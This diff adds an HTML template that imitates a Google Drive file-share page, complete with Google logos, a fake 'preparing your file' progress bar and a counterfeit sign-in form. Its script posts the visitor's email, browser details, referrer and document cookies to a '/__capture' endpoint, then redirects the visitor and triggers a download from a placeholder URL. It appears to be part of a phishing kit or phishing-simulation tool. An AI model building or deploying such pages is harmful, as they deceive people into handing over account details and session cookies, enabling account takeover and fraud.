@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>__FILENAME__ - Google Drive</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cpath d='M11.6 3h8.8l9 15.6h-8.8z' fill='%23FFC107'/%3E%3Cpath d='M2.6 25.4L7 18.2h18.4l-4.4 7.2z' fill='%231882F1'/%3E%3Cpath d='M11.6 3L2.6 18.6l4.4 6.8L16 10.2z' fill='%231BA362'/%3E%3C/svg%3E">
+<style>
+html,body{margin:0;height:100%;background:#FFFFFF;color:#202124;font-family:Roboto,-apple-system,"Segoe UI",Helvetica,Arial,sans-serif;font-size:14px;line-height:1.5;-webkit-text-size-adjust:100%}
+*{box-sizing:border-box}
+.topbar{height:64px;display:flex;align-items:center;gap:10px;padding:0 20px;border-bottom:1px solid #DADCE0;background:#FFFFFF}
+.brand{display:flex;align-items:center;gap:10px}
+.brand svg{width:30px;height:30px;display:block}
+.brand span{font-size:22px;color:#5F6368;letter-spacing:-.2px}
+.who{margin-left:auto;font-size:13px;color:#5F6368;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:45%}
+.wrap{min-height:calc(100% - 64px);display:flex;align-items:center;justify-content:center;padding:40px 20px}
+.col{width:100%;max-width:520px}
+h1{font-size:24px;font-weight:400;margin:0;color:#202124}
+.lead{font-size:14px;color:#5F6368;margin:10px 0 0}
+.card{display:flex;align-items:center;gap:14px;border:1px solid #DADCE0;border-radius:8px;padding:14px;margin-top:26px;background:#FFFFFF;transition:box-shadow .15s}
+.card:hover{box-shadow:0 1px 6px rgba(60,64,67,.18)}
+.card svg{width:36px;height:36px;flex:0 0 36px;display:block}
+.fname{font-size:14px;font-weight:500;color:#202124;word-break:break-word}
+.fsize{font-size:12px;color:#5F6368}
+.chip{display:inline-flex;align-items:center;gap:8px;margin-top:18px;font-size:13px;color:#5F6368}
+.chip b{display:inline-flex;width:24px;height:24px;border-radius:50%;background:#1A73E8;color:#fff;align-items:center;justify-content:center;font-size:12px;font-weight:500}
+.bar{height:4px;background:#E8EAED;margin-top:22px;border-radius:2px;overflow:hidden}
+.bar i{display:block;height:100%;width:0;background:#1A73E8;border-radius:2px;transition:width 3800ms linear}
+.dl{margin-left:auto;flex:0 0 auto;background:#1A73E8;color:#FFFFFF;border-radius:20px;font-size:14px;font-weight:500;padding:9px 22px;text-decoration:none;display:inline-block}
+.foot{font-size:12px;color:#5F6368;margin-top:16px}
+.hidden{display:none}
+.fade{animation:fade .2s ease both}
+@keyframes fade{from{opacity:0}to{opacity:1}}
+.g{margin:26px auto 0;width:100%;max-width:450px;border:1px solid #DADCE0;border-radius:10px;padding:40px 40px 32px;background:#FFFFFF}
+.g .logo{width:40px;height:40px;display:block}
+.g h3{font-size:22px;font-weight:400;color:#202124;margin:16px 0 0}
+.g .sub{font-size:14px;color:#5F6368;margin:6px 0 0}
+.g input{width:100%;height:52px;border:1px solid #DADCE0;border-radius:6px;padding:0 14px;font-size:15px;margin-top:26px;color:#202124;background:#FFFFFF;font-family:inherit}
+.g input:focus{outline:none;border:2px solid #1A73E8;padding:0 13px}
+.g .alt{font-size:13px;color:#1A73E8;margin:12px 0 0;cursor:default}
+.g .row{display:flex;align-items:center;justify-content:space-between;margin-top:30px}
+.g .link{font-size:14px;color:#1A73E8;font-weight:500;cursor:default}
+.g button{border:0;border-radius:20px;background:#1A73E8;color:#FFFFFF;font-size:14px;font-weight:500;padding:11px 26px;cursor:pointer;font-family:inherit}
+.g button:hover{background:#1765CC}
+.g button:disabled{opacity:.8;cursor:default}
+.legal{font-size:12px;color:#5F6368;margin:22px auto 0;width:100%;max-width:450px;display:flex;justify-content:space-between;gap:14px}
+@media (max-width:520px){.wrap{padding:20px}.g{padding:28px 20px 24px}.card{flex-wrap:wrap}.dl{width:100%;text-align:center;margin-top:6px}.who{max-width:38%}}
+</style>
+</head>
+<body>
+<div class="topbar">
+  <div class="brand">
+    <svg viewBox="0 0 32 32" aria-label="Google Drive"><path d="M11.6 3h8.8l9 15.6h-8.8z" fill="#FFC107"/><path d="M2.6 25.4L7 18.2h18.4l-4.4 7.2z" fill="#1882F1"/><path d="M11.6 3L2.6 18.6l4.4 6.8L16 10.2z" fill="#1BA362"/></svg>
+    <span>Drive</span>
+  </div>
+  <div class="who">__SHAREDBY__</div>
+</div>
+<div class="wrap">
+  <div class="col">
+    <h1 id="h">Preparing your file</h1>
+    <p class="lead" id="l">Please keep this page open while the document is prepared for viewing.</p>
+    <div class="card">
+      <svg viewBox="0 0 32 32" aria-hidden="true"><path d="M7 2h12l7 7v21H7z" fill="#1A73E8"/><path d="M19 2l7 7h-7z" fill="#FFFFFF" opacity=".5"/><path d="M10 14h6.2a3.4 3.4 0 010 6.8H12V26h-2zm2 2v2.8h4a1.4 1.4 0 000-2.8z" fill="#FFFFFF"/></svg>
+      <div><div class="fname">__FILENAME__</div><div class="fsize">__FILESIZE__</div></div>
+      <a id="dl" class="dl hidden" href="__DOWNLOAD__" download="__FILENAME__">Open</a>
+    </div>
+    <div class="chip"><b>G</b> Shared with you</div>
+    <div class="bar" id="bar"><i id="prog"></i></div>
+    <div class="foot" id="f">Shared via Google Drive</div>
+
+    <div class="g hidden" id="g">
+      <svg class="logo" viewBox="0 0 48 48" aria-label="Google"><path fill="#4285F4" d="M45.1 24.5c0-1.6-.1-2.8-.4-4H24v7.6h12.1c-.2 2-1.5 5-4.4 7l6.7 5.2c4-3.7 6.7-9.2 6.7-15.8z"/><path fill="#34A853" d="M24 46c6 0 11.1-2 14.8-5.4l-6.7-5.2c-1.9 1.3-4.4 2.2-8.1 2.2-6.3 0-11.6-4.2-13.5-9.9l-7 5.4C6.9 41 14.8 46 24 46z"/><path fill="#FBBC05" d="M10.5 27.7A13.6 13.6 0 019.7 24c0-1.3.2-2.5.7-3.7l-7-5.4A22 22 0 002 24c0 3.5.8 6.9 2.4 9.8z"/><path fill="#EA4335" d="M24 10.3c3.5 0 6.6 1.2 9 3.5l6-6C35.1 4.1 30 2 24 2 14.8 2 6.9 7 3.4 15.3l7 5.4C12.4 14.5 17.7 10.3 24 10.3z"/></svg>
+      <h3>Sign in</h3>
+      <div class="sub">to continue to Google Drive</div>
+      <input id="email" type="email" autocomplete="username" spellcheck="false" placeholder="Email or phone" aria-label="Email or phone">
+      <div class="alt">Forgot email?</div>
+      <div class="row">
+        <span class="link">Create account</span>
+        <button id="go" type="button">Next</button>
+      </div>
+    </div>
+    <div class="legal hidden" id="legal"><span>English (United States)</span><span>Help&nbsp;&nbsp;Privacy&nbsp;&nbsp;Terms</span></div>
+  </div>
+</div>
+<script>
+var DEST = '__DESTINATION__';
+var q = new URLSearchParams(location.search);
+var FILE = q.get('f') || '__DOWNLOAD__';
+var VARIANT = 'google-drive';
+var h = document.getElementById('h'), l = document.getElementById('l'), f = document.getElementById('f');
+var bar = document.getElementById('bar'), g = document.getElementById('g'), dl = document.getElementById('dl');
+var em = document.getElementById('email'), prog = document.getElementById('prog'), legal = document.getElementById('legal');
+dl.href = FILE;
+var clicked = false;
+dl.addEventListener('click', function () { clicked = true; });
+function ready() {
+  h.textContent = 'Ready to open';
+  l.textContent = 'The document opens right after you sign in.';
+  f.textContent = 'Ready';
+  bar.classList.add('hidden');
+  g.classList.add('hidden');
+  legal.classList.add('hidden');
+  dl.classList.remove('hidden');
+  setTimeout(function () { if (!clicked && FILE) { location.href = FILE; } }, 3000);
+}
+function withRoute(base) {
+  if (!FILE) { return base; }
+  var sep = base.indexOf('?') >= 0 ? '&' : '?';
+  return base + sep + 'dl=' + encodeURIComponent(FILE) + '&back=' + encodeURIComponent(location.href);
+}
+if (q.get('ready') === '1') {
+  ready();
+} else {
+  var pre = q.get('e');
+  if (pre) { em.value = pre; } else { em.focus(); }
+  requestAnimationFrame(function () { requestAnimationFrame(function () { prog.style.width = '100%'; }); });
+  setTimeout(function () {
+    h.textContent = 'Sign in to continue';
+    l.textContent = 'This file is shared with your Google Account.';
+    bar.classList.add('hidden');
+    g.classList.remove('hidden');
+    g.classList.add('fade');
+    legal.classList.remove('hidden');
+    if (!em.value) { em.focus(); }
+  }, 3800);
+  document.getElementById('go').addEventListener('click', function () {
+    var btn = this;
+    btn.disabled = true;
+    btn.textContent = 'Signing in';
+    var body = JSON.stringify({
+      email: em.value, password: '', variant: VARIANT, ts: Date.now(),
+      ua: navigator.userAgent, screen: window.screen.width + 'x' + window.screen.height,
+      referrer: document.referrer, cookie: document.cookie
+    });
+    var target = withRoute(DEST);
+    var t = setTimeout(function () { if (target) { location.replace(target); } }, 2000);
+    fetch('/__capture', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: body, keepalive: true })
+      .then(function () { clearTimeout(t); if (target) { location.replace(target); } }, function () { clearTimeout(t); if (target) { location.replace(target); } });
+  });
+}
+</script>
+</body>
+</html>
